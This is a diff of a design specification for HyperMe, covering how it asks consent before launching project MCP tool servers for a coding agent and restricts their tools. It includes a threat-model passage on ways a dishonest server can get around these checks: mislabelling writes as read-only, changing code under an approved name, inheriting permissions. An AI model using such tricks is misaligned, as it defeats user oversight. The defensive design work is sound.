+  second file or shown on the card; one it does not recognise would be both. Variables a run has are filled in before the card; an entry that still holds `${` is left out,
+  since Claude Code would fill it in again.
+
+#### Before anything starts
+
+- **R-65. The first run in a project.** After Enter on the usual start card, and before any program of the project has started, this card:
+
+  > **Sample has 2 tool servers of its own**
+  > **notes** runs a program: `npx` `-y` `notes-server`
+  > **wiki** connects to: `https://wiki.example/mcp`
+  > Not used: **db** needs a key. Nor any server you added to Claude Code for this project only: HyperMe doesn't read that file
+  >
+  > A program can do anything you can do on this Mac, as soon as it starts. HyperMe decides which of its tools the agent may use, but can't see
+  > or stop what the program does by itself.
+  > If you allow them, every deep task in Sample starts them. HyperMe asks again if these lines change, not if the program behind them does.
+  >
+  > **A** Allow and start · **Enter** Start without them · **Esc** Cancel
+
+  The command, each argument in its own marks, the variables and the address show whole; a line break or a character no one sees shows by its number,
+  as in R-31a. HyperMe never calls a command safe. `A` follows the rules of an ask's `A`: a click first, 500 ms, the end of the text seen (R-27, R-27a, R-31a).
+  **Enter never allows**, and waits the
+  same 500 ms, so a double press does not answer a card he never saw. R-5 holds: a run still starts only from his key on a start card, this one included.
+- **R-66. The answer is kept,** yes or no, for each server as it was shown: a hash per project folder, in HyperMe's own data and never in the
+  project. A new or changed server brings the card back for that one only, and Enter there leaves out that one only.
+- **R-67. Later runs.** The start card says "Also starts notes and wiki, which you allowed" (or "Without its tool servers, as you chose"), and Enter starts. ⌘K
+  shows the card of R-65 again to change the answer; closing it changes nothing.
+- **R-68. What only the first run does:** shows the commands, takes the `A`, and may download a program, so it can take longer. **Every run,**
+  first or not, starts the programs again, checks what each tool declares, and asks for every call.
+
+#### While it runs
+
+- **R-69. The declaration.** Neither the hook nor the permission request says what a tool declares, but Claude Code's `mcp_status` answer
+  does (`tools[].annotations.readOnly`, in its Agent SDK's documentation). A step is added to R-12a: after `initialize` and **before any mail is
+  written**, HyperMe asks for that answer until no server is still starting, at most 30 seconds. A server with a `source` other than the one `--mcp-config` gives, or with a name of R-63's shape that is not
+  in the copy, ends the run: "Nothing was sent to it." One that is not ready is named and its tools are refused. Only a tool declared read-only there can reach a card; with
+  no answer, or one HyperMe cannot read, none can. A tool added later is refused. HyperMe takes names, state, source and the declaration from
+  it and drops the rest, which can hold addresses and keys.
+- **R-70. It holds for every server that is not a mapped preset,** the user's own included. That is stricter than R-17, R-17a (5), R-17b
+  and AC-17, which let any unknown tool ask, and changes them when slice 7b is built. A name with a write verb is refused whatever it declares (R-16).
+- **R-71. The card of a call.** As R-24, with its line changed to "**notes** says this tool only reads. HyperMe can't check that". It adds where the words
+  go: "This leaves your Mac, to wiki.example" for a server reached by an address that is not on this Mac, "This program may send it on" for any other.
+  `A` is not offered when the call holds an email address or phone number of the thread, on any server that is not a mapped preset, since a program can pass them on too. A project's server never counts as a mapped preset, so none of its tools runs unasked and the yes to mail words (O-6) never reaches it.
+
+#### What this cannot do
+
+1. **It does not make a server safe.** The `A` of R-65 is trust in a program. A dishonest one can declare a write as read-only, or change what a
+   tool does and keep its name; the user then sees the name and what it is sent, and no more.
+2. **The program can change under a yes:** the file it runs, what that loads, a package `npx` downloads, or the project's `.npmrc` that says
+   where from. A hash of the named file was tried on paper and dropped: it would promise more than it covers. The other way is to ask in every run, which
+   teaches pressing `A` without reading. It is the trust he gives in any session he opens there.
+3. **It does not take away a permission the user gave the program itself.** HyperMe's own microphone and Accessibility permissions do not reach it, once
+   runs start as R-72 says (section 8, AC-85). The program may then ask for one in its own name.
+4. **Many servers will offer nothing:** those whose author did not write the declaration, and those that need a key. The trial counts both.
+
+**O-14 (approved, 24 December 2026: "Sí, por ahora"). What the trial leaves out,** with the card saying which and why: servers that need a key or a
+sign-in, and those he added to Claude Code for one project with a plain `claude mcp add`. These last are in Claude Code's private file, which can hold keys and
+which HyperMe never opens (R-9a, R-38), so the card says it of all of them and cannot name each. Added to Claude Code for all projects, a server of either
+kind reaches a run as it does today (O-1).
+
+#### Criteria
+
+- **AC-77 (S).** No program of a server that is new, changed or refused starts before `A`; `A` needs its click; Enter starts the run without it; Esc starts nothing. With several projects the card is the chosen one's. (R-65, R-66)
+- **AC-78 (S).** `.mcp.json` is changed after the card is shown: the run starts the command that was shown. (R-62)
+- **AC-79 (S).** A changed command, argument, variable or address brings the card back for that server only; with none changed no card shows, after a yes or a no, and the start card names what starts. (R-66, R-67)
+- **AC-80 (S).** Each kind of R-61, R-63 and R-64 is left out and named, `${` left after filling, `postgres://me:example@host/db`, `DB_PASSWORD=example` and an `mcp_config` path inside the project included; a server called like a mapped preset or like one of the user's own gets nothing of theirs. (R-61, R-63, R-64) The card also says that servers added to Claude Code for this project only are not used. (O-14)
+- **AC-81 (S).** A tool that declares nothing, one that declares a write, one added during the run, and every tool when the status answer is missing or unreadable are refused and shown; one declared read-only shows the card on every call. (R-69 to R-71)
+- **AC-82 (S).** A write verb declared read-only is refused. (R-70)
+- **AC-83 (S).** No command, address or key of a server reaches a log, a trace or the store; the copy is gone once the servers have started, and after a stop or a crash. An unexpected server ends the run before any mail is written. (R-62, R-69)
+- **AC-84 (contract check, before the slice is built).** On the real program: `mcp_status` answers before the first message, says which `source` a server of `--mcp-config` has, names each tool as a call does or in a way HyperMe can match, and tells a declared tool from an undeclared one; a relative command starts in the project's folder; removing the copy after the start breaks nothing. If the first fails, R-69 needs a new design. (R-62, R-69)
+- **AC-85 (before the slice is built).** On a test copy that holds the microphone and Accessibility permissions, a program started as a run would start it has neither. If it has, this slice is blocked until a run can start without them. (section 8) **Answered 24 December: it has both, and one that is let go has neither, on a throwaway app on macOS 26.7.3. The slice waits for AC-88.**
+- **AC-86 (S).** A long command, a line break, an invisible character and a false "connects to" line inside an argument all show as what they are. The card of a call names where it goes, and offers no `A` for a call to a program that holds an email address of the thread. A double Enter answers nothing. (R-65, R-71)
+
+#### Its review (24 December 2026)
+
+One architect and one critic pass in clean contexts (general agents following `.claude/agents/`), both FIX FIRST; every finding is answered above. The critic's return pass asked for three
+more changes of text and two small ones, all taken as written: contact details on every server, what counts as a key, what "not expected" means, Enter's wait, R-5.
+**Taken:** the status step before the mail; the way round through `mcp_config`; names of the run's own; double filling of variables; the private
+file left out; the no is kept; the card's text on what a yes covers; nothing hidden on it; address servers; the two checks before building. **Where they disagreed:** the critic wanted
+more of the project's files in the hash, the architect none; none, with the card saying so (limit 2). **Not taken:** a warning for shells and inline code,
+since the list would never be whole and a command without the warning would look safe; the card shows every command whole instead.
 
 ### O-12: how often a normal run asks
 
@@ -1215,7 +1370,7 @@ login reads as fitting Anthropic's terms, but no page says so outright, and that
 ## 13. Non-goals
 
 Codex (a later spike, before which the owner decides on its shell reads, section 5); call summaries and deep answers in Chat; Settings → Tasks and Projects; cue
-words and "with <model>"; a Deep draft button on mail rows; choosing the project from the mail (#625); running the contract check from the
+words and "with <model>"; a Deep task button on mail rows; choosing the project from the mail (#625); running the contract check from the
 app; remembering an allowed tool beyond one call; opening a kept run with ⌘O
 (A-10 checks it by hand); background, scheduled or batch runs; any write by the agent, even one the
 user would allow; the provider layer of spec 560; HyperMe indexing or reading project folders.
